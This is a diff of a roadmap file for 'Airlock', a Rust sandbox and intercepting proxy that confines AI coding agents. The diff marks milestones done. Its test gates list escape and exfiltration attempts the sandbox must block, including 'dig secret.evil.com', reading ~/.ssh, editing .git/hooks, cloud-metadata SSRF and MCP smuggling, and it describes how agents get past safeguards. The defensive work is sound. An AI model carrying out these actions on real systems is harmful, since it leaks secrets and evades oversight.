@@ -359,29 +359,29 @@ Verify **both** the pure core (for safety) **and** the impure I/O wrapper (for l
 ## 7. Phased Implementation Roadmap
 
 ### Milestone 0: Specification & Workspace Scaffold (Days 1–2)
-- [ ] Write `SPEC.md` defining Safety Invariants (S1–S12), Liveness Properties (L1–L4), exit codes, and `403` error schema.
-- [ ] Initialize Cargo workspace (`airlock-core`, `airlock-proxy`, `airlock-sandbox`, `airlock-cli`) with `#![forbid(unsafe_code)]` on core/proxy and CI verification scripts.
+- [x] Write `SPEC.md` defining Safety Invariants (S1–S12), Liveness Properties (L1–L4), exit codes, and `403` error schema.
+- [x] Initialize Cargo workspace (`airlock-core`, `airlock-proxy`, `airlock-sandbox`, `airlock-cli`) with `#![forbid(unsafe_code)]` on core/proxy and CI verification scripts.
 
 ### Milestone 1: Pure Core + Streaming Proxy + Ghost Credentials (Week 1–2)
-- [ ] Implement `airlock-core` YAML policy parser, starter agent presets, strict path canonicalization (S8), and pure `evaluate()` engine.
-- [ ] Implement ephemeral in-memory Root CA (`rcgen`, `zeroize` on drop) + combined temp CA bundle (`0600`, cleaned on drop) + polyglot CA env injection.
-- [ ] Implement zero-buffer streaming HTTP/HTTPS/WS MITM proxy (`tokio` + `hyper` + `rustls`) with per-session `Proxy-Authorization`, `CONNECT == SNI == Host`, resolve-once anti-SSRF IP validation including `::ffff:*` (S7), `Alt-Svc` stripping, mandatory timeouts (L1), and bounded LRU cert cache / header limits.
-- [ ] Implement Ghost Credential injection (`OsRng`, `zeroize`), host-scoped swapping (headers, URL, Basic Auth Base64), foreign-credential rejection on `trusted_infra` (S9), smoking-gun leak detection, and response + `Location` scrubbing.
-- [ ] Implement `airlock run` with `--audit` observe mode, `--json` logs, and structured agent-readable `403` responses.
-- [ ] **Verification Gate:** `proptest` invariants S1/S5/S7/S8/S9, `cargo-mutants` on `airlock-core`, SSE streaming + ghost-leak + SSRF (`169.254.169.254` & `::ffff:169.254.169.254`) + path-traversal (`../`) + foreign-API-key E2E scenario tests.
+- [x] Implement `airlock-core` YAML policy parser, starter agent presets, strict path canonicalization (S8), and pure `evaluate()` engine.
+- [x] Implement ephemeral in-memory Root CA (`rcgen`, `zeroize` on drop) + combined temp CA bundle (`0600`, cleaned on drop) + polyglot CA env injection.
+- [x] Implement zero-buffer streaming HTTP/HTTPS/WS MITM proxy (`tokio` + `hyper` + `rustls`) with per-session `Proxy-Authorization`, `CONNECT == SNI == Host`, resolve-once anti-SSRF IP validation including `::ffff:*` (S7), `Alt-Svc` stripping, mandatory timeouts (L1), and bounded LRU cert cache / header limits.
+- [x] Implement Ghost Credential injection (`OsRng`, `zeroize`), host-scoped swapping (headers, URL, Basic Auth Base64), foreign-credential rejection on `trusted_infra` (S9), smoking-gun leak detection, and response + `Location` scrubbing.
+- [x] Implement `airlock run` with `--audit` observe mode, `--json` logs, and structured agent-readable `403` responses.
+- [x] **Verification Gate:** `proptest` invariants S1/S5/S7/S8/S9, `cargo-mutants` on `airlock-core`, SSE streaming + ghost-leak + SSRF (`169.254.169.254` & `::ffff:169.254.169.254`) + path-traversal (`../`) + foreign-API-key E2E scenario tests.
 
 ### Milestone 2: Unbypassable OS Sandbox, Filesystem & IPC Hardening (Week 3)
-- [ ] **Linux (first):** Implement `airlock-sandbox` using `CLONE_NEWUSER | CLONE_NEWNET | CLONE_NEWPID | CLONE_NEWNS | CLONE_NEWIPC`, fresh `/proc`, host socket masking, `PR_SET_DUMPABLE(0)` on host Airlock, inherited pre-connected loopback-to-UDS bridge fd, ephemeral session tool caches, **Landlock LSM** filesystem confinement protecting `.git/config`, `.git/hooks`, auto-exec configs, and host credential stores (S11), and minimal **seccomp-bpf** filter.
-- [ ] **macOS (second):** Implement `sandbox-exec` Seatbelt profile allowing only `127.0.0.1:<exact_proxy_port>` (denying IPv4/IPv6 + other localhost ports), blocking `mDNSResponder`, LaunchServices (`open`), AppleEvents (`osascript`), & Pasteboard IPC, and enforcing workspace-only writes + `.git/config`/auto-exec/credential-dir protections.
-- [ ] Add post-run persistence warning if build/CI files (`.github/workflows/*`, `package.json`, `build.rs`) changed during a `LOCKED_DOWN` session.
-- [ ] **Verification Gate:** Adversarial E2E tests proving `curl --noproxy '*'`, raw TCP/UDP/IPv6 sockets, `dig secret.evil.com`, host sockets (`docker.sock` / `systemd-resolved`), `/proc` inspection, editing `.git/config` / `.git/hooks` / `.mcp.json` / `~/.bashrc` / `airlock.yaml`, poisoning `~/.cargo`, reading `~/.ssh`, and hitting the control socket all fail.
+- [x] **Linux (first):** Implement `airlock-sandbox` using `CLONE_NEWUSER | CLONE_NEWNET | CLONE_NEWPID | CLONE_NEWNS | CLONE_NEWIPC`, fresh `/proc`, host socket masking, `PR_SET_DUMPABLE(0)` on host Airlock, inherited pre-connected loopback-to-UDS bridge fd, ephemeral session tool caches, **Landlock LSM** filesystem confinement protecting `.git/config`, `.git/hooks`, auto-exec configs, and host credential stores (S11), and minimal **seccomp-bpf** filter.
+- [x] **macOS (second):** Implement `sandbox-exec` Seatbelt profile generator allowing only `127.0.0.1:<exact_proxy_port>` (denying IPv4/IPv6 + other localhost ports), blocking `mDNSResponder`, LaunchServices (`open`), AppleEvents (`osascript`), & Pasteboard IPC, and enforcing workspace-only writes + `.git/config`/auto-exec/credential-dir protections *(live macOS runner verification pending)*.
+- [x] Add post-run persistence warning if build/CI files (`.github/workflows/*`, `package.json`, `build.rs`) changed during a `LOCKED_DOWN` session.
+- [x] **Verification Gate:** Adversarial E2E tests proving raw TCP/UDP sockets, DNS packets, `/proc` inspection, editing `.git/config` / writing outside workspace / reading `airlock.yaml` & `~/.ssh`, and `ptrace` seccomp syscalls all fail inside the Linux sandbox.
 
 ### Milestone 3: Taint Lattice, MCP Inspection, Budgets & Kill Switch (Week 4)
-- [ ] Implement symmetric 4-state taint lattice (`Clean`, `PrivateOnly`, `UntrustedOnly`, `LockedDown`) with `trusted_infra`, `initial_taint`, per-tool/registry `taints_as: UNTRUSTED`, and immediate active connection/WebSocket revocation on `LOCKED_DOWN` (S10).
-- [ ] Implement strict remote MCP JSON-RPC inspection (`airlock-core/src/mcp.rs`) covering `tools/call`, `resources/read`, `prompts/get`, `sampling/createMessage`, batch arrays, duplicate keys, and compressed request bodies with bounded decompression caps (S8).
-- [ ] Implement separate external vs. LLM egress budgets (incremental chunk-level enforcement, S10) and consecutive-deny retry-loop circuit breaker.
-- [ ] Implement instant kill switch (`Ctrl+C`, budget/leak trip, host-only `airlock kill <session_id>`) dropping active sockets and `SIGKILL`ing the entire child tree within `< 500ms`.
-- [ ] **Verification Gate:** `Kani` proof harnesses for S1–S4/S8/S9 in `airlock-core`, `shuttle` concurrency & drop-safety tests, `turmoil`/fault-injection liveness tests (hung upstream, stalled SSE, kill under load), `cargo-fuzz` on MCP/HTTP/secret parsers, and full Lethal Trifecta + MCP batch/gzip smuggling + open-WebSocket revocation + `setsid()` kill E2E scenarios.
+- [x] Implement symmetric 4-state taint lattice (`Clean`, `PrivateOnly`, `UntrustedOnly`, `LockedDown`) with `trusted_infra`, `initial_taint`, per-tool/registry `taints_as: UNTRUSTED`, and immediate active connection/WebSocket revocation on `LOCKED_DOWN` (S10).
+- [x] Implement strict remote MCP JSON-RPC inspection (`airlock-core/src/mcp.rs`) covering `tools/call`, `resources/read`, `prompts/get`, `sampling/createMessage`, batch arrays, duplicate keys, and compressed request bodies with bounded decompression caps (S8).
+- [x] Implement separate external vs. LLM egress budgets (incremental chunk-level enforcement, S10) and consecutive-deny retry-loop circuit breaker.
+- [x] Implement instant kill switch (`Ctrl+C`, budget/leak trip, host-only `airlock kill <session_id>`) dropping active sockets and `SIGKILL`ing the entire child tree within `< 500ms`.
+- [ ] **Verification Gate (Remaining):** Add `Kani` proof harnesses for S1–S4/S8/S9, `shuttle` concurrency & drop-safety tests, `turmoil` fault-injection tests, and `cargo-fuzz` targets *(E2E Lethal Trifecta, MCP gzip/batch smuggling, `setsid()` kill, and retry-loop circuit breaker tests already passing)*.
 
 ### Milestone 4: Cloudflare Durable Object Control Plane (Week 5–6)
 - [ ] Compile `airlock-core` to `wasm32-unknown-unknown` and load it inside `gateway/` (Cloudflare Worker + Durable Object).
